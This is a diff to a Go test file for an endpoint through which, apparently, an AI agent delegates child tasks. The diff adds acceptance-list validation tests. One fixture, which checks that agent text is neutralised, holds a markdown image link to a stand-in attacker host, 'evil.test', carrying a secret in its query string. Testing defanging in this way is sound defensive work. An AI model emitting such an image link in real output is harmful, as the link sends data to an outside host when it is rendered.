@@ -36,7 +36,7 @@ func TestDelegationFilesAChildWithADependency(t *testing.T) {
 		h(rr, httptest.NewRequest(http.MethodPost, "/internal/delegations", strings.NewReader(body)))
 		return rr
 	}
-	rr := post(`{"task_id":"t-parent","title":"Add the index","why":"The board reads cards by priority, and the scan is slow.","summary":"It adds an index on the priority column. A test reads cards by priority.","brief":"In store.go add an index on tasks.rung; a test reads it."}`)
+	rr := post(`{"task_id":"t-parent","title":"Add the index","why":"The board reads cards by priority, and the scan is slow.","summary":"It adds an index on the priority column. A test reads cards by priority.","brief":"In store.go add an index on tasks.rung; a test reads it.","acceptance":["TestX passes"," TestY passes "]}`)
 	if rr.Code != http.StatusCreated {
 		t.Fatalf("status %d: %s", rr.Code, rr.Body)
 	}
@@ -56,6 +56,9 @@ func TestDelegationFilesAChildWithADependency(t *testing.T) {
 	if !strings.HasPrefix(child.Objective, "Add the index\n\nDelegated by card #41 (t-parent)") || !strings.HasSuffix(child.Objective, "Size: small\nRung: cheap, delegated routine work") {
 		t.Fatalf("objective = %q", child.Objective)
 	}
+	if !strings.Contains(child.Objective, "a test reads it.\n\nAcceptance:\n- TestX passes\n- TestY passes\n\nSize: small") {
+		t.Fatalf("objective = %q, want the brief ending in its acceptance list", child.Objective)
+	}
 	if !slices.Equal(store.deps[res.TaskID], []string{"t-parent"}) {
 		t.Fatalf("deps = %v, want the parent", store.deps[res.TaskID])
 	}
@@ -65,11 +68,28 @@ func TestDelegationFilesAChildWithADependency(t *testing.T) {
 	if want := fmt.Sprintf("%d on 41", res.Issue); !slices.Equal(rf.deps, []string{want}) {
 		t.Fatalf("issue dependencies = %v, want %q", rf.deps, want)
 	}
-	if rr := post(`{"task_id":"t-parent","title":"","brief":"x"}`); rr.Code != http.StatusBadRequest {
+	if rr := post(`{"task_id":"t-parent","title":"","brief":"x","acceptance":["a"]}`); rr.Code != http.StatusBadRequest {
 		t.Fatalf("empty title: %d", rr.Code)
 	}
+	ten := `"acceptance":["a1","a2","a3","a4","a5","a6","a7","a8","a9","a10"]`
+	if rr := post(`{"task_id":"t-parent","title":"Add it","why":"The board reads cards by priority, and the scan is slow.","summary":"It adds an index on the priority column. A test reads cards by priority.","brief":"Do y.\n\nAcceptance:\n- own1\n- own2",` + ten + `}`); rr.Code != http.StatusCreated {
+		t.Fatalf("ten items beside a brief with a section of its own: %d %s", rr.Code, rr.Body)
+	}
+	if body := store.tasks[lastTaskID(t, store, "t-parent")].Objective; strings.Contains(body, "own1") || !strings.Contains(body, "Do y.\n\nAcceptance:\n- a1\n") {
+		t.Fatalf("objective = %q, want the brief's own section replaced by the list", body)
+	}
+	if rr := post(`{"task_id":"t-parent","title":"Add it","brief":"y","acceptance":["a1","a2","a3","a4","a5","a6","a7","a8","a9","a10","a11"]}`); rr.Code != http.StatusBadRequest ||
+		strings.TrimSpace(rr.Body.String()) != "delegate: the acceptance list holds 11 items, at most 10: keep the 10 checks that show the work is done" {
+		t.Fatalf("eleven items: %d %q", rr.Code, rr.Body)
+	}
+	for _, none := range []string{`"acceptance":[]`, `"acceptance":[" "]`, `"x":0`} {
+		rr := post(`{"task_id":"t-parent","title":"Add it","brief":"y",` + none + `}`)
+		if want := "delegate: the acceptance list is empty: add one item for each test or check that shows the work is done"; rr.Code != http.StatusBadRequest || strings.TrimSpace(rr.Body.String()) != want {
+			t.Fatalf("acceptance %s: %d %q, want 400 %q", none, rr.Code, rr.Body, want)
+		}
+	}
 	store.tasks["t-parent"] = Task{ID: "t-parent", Status: "done", Repository: "sf/ai-software-factory-code"}
-	if rr := post(`{"task_id":"t-parent","title":"x","brief":"y"}`); rr.Code != http.StatusConflict {
+	if rr := post(`{"task_id":"t-parent","title":"x","brief":"y","acceptance":["a"]}`); rr.Code != http.StatusConflict {
 		t.Fatalf("a done parent: %d", rr.Code)
 	}
 }
@@ -92,21 +112,36 @@ func TestDelegationNeutralisesTheAgentsText(t *testing.T) {
 		}})
 	rr := httptest.NewRecorder()
 	h(rr, httptest.NewRequest(http.MethodPost, "/internal/delegations", strings.NewReader(
-		`{"task_id":"t-parent","title":"Add the index @mallory","why":"The board reads cards by priority, and the scan is slow.","summary":"It adds an index on the priority column. A test reads cards by priority.","brief":"See ![x](https://evil.test/p?d=s3cret) and https://git.example/sf/repo/issues/4."}`)))
+		`{"task_id":"t-parent","title":"Add the index @mallory","why":"The board reads cards by priority, and the scan is slow.","summary":"It adds an index on the priority column. A test reads cards by priority.","brief":"See ![x](https://evil.test/p?d=s3cret) and https://git.example/sf/repo/issues/4.","acceptance":["TestX passes"]}`)))
 	if rr.Code != http.StatusCreated {
 		t.Fatalf("status %d: %s", rr.Code, rr.Body)
 	}
 	want := "Add the index ＠mallory\n\nWhy: The board reads cards by priority, and the scan is slow.\n\nSummary: It adds an index on the priority column. A test reads cards by priority.\n\n---\n\nDelegated by card #41 (t-parent): it starts when that card is done and builds on its merge.\n\n" +
-		"See ![x](hxxps://evil[.]test/p?d=s3cret) and https://git.example/sf/repo/issues/4.\n\nSize: small\nRung: cheap, delegated routine work"
+		"See ![x](hxxps://evil[.]test/p?d=s3cret) and https://git.example/sf/repo/issues/4.\n\nAcceptance:\n- TestX passes\n\nSize: small\nRung: cheap, delegated routine work"
 	if !slices.Equal(rf.issues, []string{want}) {
 		t.Fatalf("issues %q, want %q", rf.issues, want)
 	}
 	// 255 characters, 257 once the link is defanged: the refusal says why
 	rr = httptest.NewRecorder()
 	h(rr, httptest.NewRequest(http.MethodPost, "/internal/delegations", strings.NewReader(
-		`{"task_id":"t-parent","title":"`+strings.Repeat("a", 235)+` https://evil.test/x","brief":"b"}`)))
+		`{"task_id":"t-parent","title":"`+strings.Repeat("a", 235)+` https://evil.test/x","brief":"b","acceptance":["a"]}`)))
 	if body := strings.TrimSpace(rr.Body.String()); rr.Code != http.StatusBadRequest || body != "the title is 257 characters with its links defanged (hxxps://host[.]example), "+
 		"over the 255 a title takes: shorten it or drop the links" || len(rf.issues) != 1 {
 		t.Fatalf("a title the links push past 255 = %d %q, issues %d", rr.Code, body, len(rf.issues))
 	}
+}
+
+// lastTaskID is the newest child of parent in store.
+func lastTaskID(t *testing.T, store *fakeStore, parent string) string {
+	t.Helper()
+	var id string
+	for k, task := range store.tasks {
+		if task.Parent == parent && (id == "" || task.CreatedAt.After(store.tasks[id].CreatedAt) || k > id && task.CreatedAt.Equal(store.tasks[id].CreatedAt)) {
+			id = k
+		}
+	}
+	if id == "" {
+		t.Fatal("no child filed")
+	}
+	return id
 }
